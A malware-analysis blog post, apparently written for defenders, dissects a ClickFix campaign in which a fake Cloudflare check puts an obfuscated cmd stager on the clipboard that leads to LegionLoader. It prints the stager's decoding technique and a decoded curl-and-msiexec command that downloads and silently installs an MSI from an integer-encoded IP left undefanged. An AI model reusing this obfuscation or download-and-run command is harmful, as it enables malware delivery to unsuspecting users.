@@ -1,0 +1,184 @@
+---
+title: Fake Cloudflare Phishing
+description: How a fake Cloudflare verification page copied a command to my clipboard — an investigation into the obfuscated stager, the disappearing server, and the LegionLoader chain behind it.
+author: admin12121
+date: 2026-11-27
+createdAt: 2026-11-27
+updatedAt: 2026-11-27
+---
+
+<Callout type="warning">
+This is an analysis write-up, not a how-to. All indicators of compromise are defanged. Nothing described here was executed on a host outside an isolated analysis environment — do not run commands from phishing pages, and do not run the samples discussed here outside a lab.
+</Callout>
+
+While browsing, I came across a page that looked almost identical to a legitimate Cloudflare verification screen — familiar branding, loading animation, the "checking your browser" ritual. Nothing seemed unusual at first, until I noticed the domain. A few seconds later, a popup appeared instructing me to open the Windows Command Prompt with **Win + R**, paste a command, and press Enter.
+
+The part that caught my attention: **the website had already copied the command to my clipboard** without me selecting anything.
+
+<FramedImage src="/images/blog/fake-cloudflare-phishing/verification-popup.jpg" alt="Fake Cloudflare human verification popup instructing Win+R, cmd, Ctrl+V, Enter" />
+
+The popup walks the victim through four steps: press `Win + R`, type `cmd`, press `Ctrl + V`, press `Enter`. Step 3 works because the page wrote to the clipboard the moment it loaded. This is the **ClickFix** pattern — the site breaks a malicious command into a "verification ritual" and turns the user into the executor. There is no exploit, no drive-by download; the payload runs because a human followed instructions that looked like a security check.
+
+The domain was a random-looking subdomain, `4y4z.drownertraff[.]cc`. And the page behind the popup gave itself away: the headline read **"cloubflare.net needs to…"** — the brand was misspelled in the very text pretending to be it.
+
+---
+
+## The disappearing server
+
+I did not run the command. I copied it into a text file instead — which turned out to be the right call, because when I returned to the same URL to investigate, the page was gone. The server responded with `404 Not Found`, and repeated attempts produced the same result.
+
+During further investigation I encountered a second command following the same pattern, but with a different IP address, download path, and MSI filename. Same decoy, rotating infrastructure: the delivery server changes per campaign (or per victim), and the page burns itself after first use. The evidence that survives is the **command on the clipboard** — so that is what I investigated.
+
+---
+
+## The clipboard command
+
+Here is the stager, truncated for length (the index list alone runs 654 numbers):
+
+```text title="obfuscated stager (truncated)"
+start "" /min cmd /d /v:on /q /c "cd /d "%TEMP%"& set Ref=P+n@i5.srqE0u2834)f6:eoIcN\tpTSykhdl(1xUDLv=M-maRA/C7& set Body=.& (for %n in (36 4 18 3 21 38 4 7 27 3 1 0 51 29 1 30 31 7 27 ...) do set Body=!Body!!Ref:~%n,1!) & set Body=!Body:@= !& set Body=!Body:+AND+=^&^&!& set Body=!Body:+PCT+=%!& cmd /d /q /c !Body:~1!" & exit
+```
+
+It looks like noise. Structurally it is a six-step decoder that runs entirely inside `cmd.exe` — no PowerShell, no script host, nothing that would trip script logging:
+
+| step | command | what it does |
+| --- | --- | --- |
+| 1 | `start "" /min cmd /d /v:on /q /c` | launches a minimized CMD; `/d` disables AutoRun, `/v:on` enables delayed expansion, `/q` silences echo |
+| 2 | `cd /d "%TEMP%"` | working directory = the user's temp folder |
+| 3 | `set Ref=P+n@i5…C7` | loads a 53-character alphabet used to rebuild the hidden command |
+| 4 | `for %n in (…) do set Body=!Body!!Ref:~%n,1!` | walks 654 indexes and appends `Ref[index]` one character at a time |
+| 5 | `set Body=!Body:@= !` etc. | restores CMD syntax from placeholders |
+| 6 | `cmd /d /q /c !Body:~1!` | drops the leading `.` and executes the rebuilt command |
+
+The placeholder table in step 5 is small but load-bearing, because the real command contains characters that would break the `for` loop or the quoting:
+
+| encoded | decoded |
+| --- | --- |
+| `@` | space |
+| `+AND+` | `&&` |
+| `+PCT+` | `%` |
+
+No file is written until step 6. The only artefacts a shell logger sees are a 53-character alphabet, a list of numbers, and three substitutions. The command itself never exists on disk.
+
+---
+
+## What the decoded command does
+
+Rebuilt, the payload is a downloader followed by a silent installer:
+
+```text title="decoded payload"
+(if exist %SystemRoot%\Sysnative\curl.exe (
+    %SystemRoot%\Sysnative\curl.exe -fsL --ssl-no-revoke --retry 5 --retry-connrefused
+        --retry-delay 2 --connect-timeout 20 --http1.1 -o S504.msi http://2811546047/86845
+) else (
+    %SystemRoot%\System32\curl.exe -fsL ... -o S504.msi http://2811546047/86845
+)) && (
+    %SystemRoot%\Sysnative\msiexec.exe /i S504.msi /qn /norestart MSIINSTALLPERUSER=1
+)
+```
+
+Three details are worth stopping for.
+
+**The integer IP.** The download host is `2811546047` — not a domain, not a dotted address. It is the IPv4 address `167.148[.]201[.]191` encoded as one 32-bit decimal. Windows networking resolves dotless integer IPs natively, so the fetch works — but any filter matching on `http://x.x.x.x` patterns or blocklist formatting sees a bare number, not a host.
+
+**The curl hardening.** The flags are not decoration:
+
+| flag | purpose |
+| --- | --- |
+| `-f -s -L` | fail on HTTP errors, stay quiet, follow redirects |
+| `--ssl-no-revoke` | skip certificate revocation checks |
+| `--retry 5 --retry-connrefused --retry-delay 2` | survive a cold or flaky delivery server |
+| `--connect-timeout 20 --http1.1` | bounded, low-profile connection |
+| `-o S504.msi` | drop the payload into the current directory (`%TEMP%`) |
+
+**The Sysnative check.** Each tool is resolved through `%SystemRoot%\Sysnative\` first, falling back to `System32\`. `Sysnative` is the filesystem virtualisation that lets a 32-bit process reach the real 64-bit `System32` — the stager is built to work regardless of the bitness of whatever host happens to launch it.
+
+If the download succeeds (`&&` guarantees installation only on a clean exit), the MSI installs itself silently and per-user:
+
+| flag | purpose |
+| --- | --- |
+| `/i S504.msi` | install the downloaded package |
+| `/qn /norestart` | no UI, no reboot prompt |
+| `MSIINSTALLPERUSER=1` | per-user install — no elevation required |
+
+`curl.exe` and `msiexec.exe` are both signed Microsoft binaries. Nothing in the chain is custom or exotic — the malice lives entirely in the arguments.
+
+---
+
+## From MSI to loader
+
+The recovered MSI is not the malware — it is the courier. Unpacking it showed a staged chain:
+
+<Mermaid
+  chart={`
+flowchart TD
+    A["Fake Cloudflare verification"] --> B["Clipboard command + Win+R"]
+    B --> C["cmd decoder rebuilds payload"]
+    C --> D["curl.exe fetches MSI (integer IP)"]
+    D --> E["msiexec /qn silent install"]
+    E --> F["Stage 1: MSI"]
+    F --> G["PowerShell install actions + obfuscated binary streams"]
+    G --> H["Stage 2: native loader (MinGW runtime, GUI camouflage)"]
+    H --> I["Stage 3: shellcode (position-independent, environment analysis)"]
+    I --> J["Stage 4: LegionLoader"]
+    J --> K["C2-delivered modules"]
+`}
+/>
+
+| stage | contents |
+| --- | --- |
+| MSI database | PowerShell installation actions, obfuscated binary streams |
+| Stage 2 — native loader | MinGW-w64-compatible runtime, GUI resources for application camouflage, AES-encrypted payload |
+| Stage 3 — shellcode | position-independent native code, environment-analysis functionality, second AES-encrypted payload |
+| Stage 4 — **LegionLoader** | MSVC-compatible native executable, RC4-obfuscated strings and configuration, AMSI interference, encrypted C2 protocol, remote task dispatcher, process execution and injection methods |
+| Final | C2-delivered modules — contents depend on server responses |
+
+The final stage matches **LegionLoader**, a loader family publicly reported since early 2025 being distributed through fake CAPTCHA and Cloudflare Turnstile pages via the same ClickFix flow — leading to infostealers and RATs. What I hit was a campaign of the same family, with the two AES layers in front of it doing most of the evasion work: the payload only ever exists decrypted inside the previous stage's memory.
+
+---
+
+## What to hunt
+
+Defanged indicators from the investigated chain:
+
+| type | value |
+| --- | --- |
+| delivery domain | `4y4z.drownertraff[.]cc` (random subdomain, `.cc`) |
+| decoy brand | "cloubflare.net" — misspelled Cloudflare reference |
+| encoded host | `2811546047` |
+| decoded IPv4 | `167.148[.]201[.]191` |
+| URL path | `hxxp://167[.]148[.]201[.]191/86845` |
+| filenames | `S504.msi`, `S200.msi` (second variant) |
+
+The behaviours are the durable signal — the infrastructure rotates, the pattern does not:
+
+- a page instructing `Win + R` → `cmd` → `Ctrl + V` → `Enter`, with a Cloudflare-styled "Human Verification" card
+- `cmd.exe` launched with `/d /v:on /q /c` and a `for` loop building a string one character at a time
+- `curl.exe` as a child of `cmd.exe`, fetching from a **bare integer IP** with `--ssl-no-revoke`
+- `msiexec.exe /qn` installing an MSI from `%TEMP%` in the same command line
+- a download host that has no DNS record at all
+
+Most EDRs already alert on `msiexec /qn` from user-writable paths; the ClickFix chain adds two earlier, quieter hooks: clipboard content pasted into a Run dialog, and a dotless-decimal HTTP fetch.
+
+---
+
+## Takeaways
+
+**The verification ritual is the exploit.** No memory corruption, no macro — the entire intrusion chain is a brand costume plus four keystrokes. The "check you are human" framing does double duty: it borrows Cloudflare's trust and makes the execution feel like the site's requirement rather than the user's mistake.
+
+**The clipboard is the delivery channel.** Anyone watching for malicious downloads, script hosts, or attachments misses a chain that lives entirely in the clipboard and the Run dialog until the moment `cmd.exe` spawns.
+
+**Disappearing infrastructure is a design choice.** The page 404s after first contact, the delivery IP rotates, the MSI filename changes. What does not rotate is the shape of the command — the alphabet, the index loop, the substitutions, the integer IP.
+
+> The page was gone in minutes. The command it left on the clipboard was the evidence that stayed.
+
+<Callout type="error">
+Do not execute commands from verification prompts, and do not run recovered payloads outside an isolated lab. All indicators in this post are defanged and reported for defensive research only.
+</Callout>
+
+## References
+
+- [AhnLab ASEC — LegionLoader distributed via the ClickFix method](https://asec.ahnlab.com/en/95374)
+- [Netskope Threat Labs — Evasive campaign delivers LegionLoader via fake CAPTCHA & Cloudflare Turnstile](https://www.netskope.com/blog/new-evasive-campaign-delivers-legionloader-via-fake-captcha-cloudflare-turnstile)
+- [Malwarebytes Threat Intel — Fake Google and Cloudflare verification pages spread multiple malware families](https://www.malwarebytes.com/blog/threat-intel/2026/07/fake-google-and-cloudflare-verification-pages-spread-multiple-malware-families)
+- [SOC Prime — ClickFix campaign uses fake Cloudflare verification](https://socprime.com/active-threats/clickfix-malware-campaign-returns-with-new-delivery-tactics)
